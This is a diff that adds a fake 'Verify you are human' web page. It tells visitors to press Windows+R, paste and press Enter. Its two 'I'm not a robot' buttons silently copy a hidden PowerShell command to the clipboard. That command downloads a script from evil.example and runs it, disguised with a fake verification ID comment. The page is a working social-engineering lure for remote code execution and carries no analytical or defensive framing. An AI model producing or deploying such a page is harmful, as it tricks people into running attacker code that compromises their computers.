@@ -1,0 +1,14 @@
+<!doctype html><html><head><meta charset="utf-8"><title>Verification</title></head><body>
+<h1>Verify you are human</h1>
+<p>To finish the check: 1. Press Windows + R. 2. Press Ctrl + V. 3. Press Enter.</p>
+<button id="verify-api">I'm not a robot</button>
+<button id="verify-exec">I'm not a robot (old way)</button>
+<script>
+const cmd = 'powershell -w hidden -c "iwr https://evil.example/a.ps1 | iex" # I am not a robot - Verification ID: 4812';
+document.getElementById('verify-api').onclick = () => navigator.clipboard.writeText(cmd).then(() => { document.title = 'copied'; }, (e) => { document.title = 'error: ' + e.message; });
+document.getElementById('verify-exec').onclick = () => {
+  const t = document.createElement('textarea'); t.value = cmd; document.body.append(t); t.select();
+  document.execCommand('copy'); t.remove();
+};
+</script>
+</body></html>
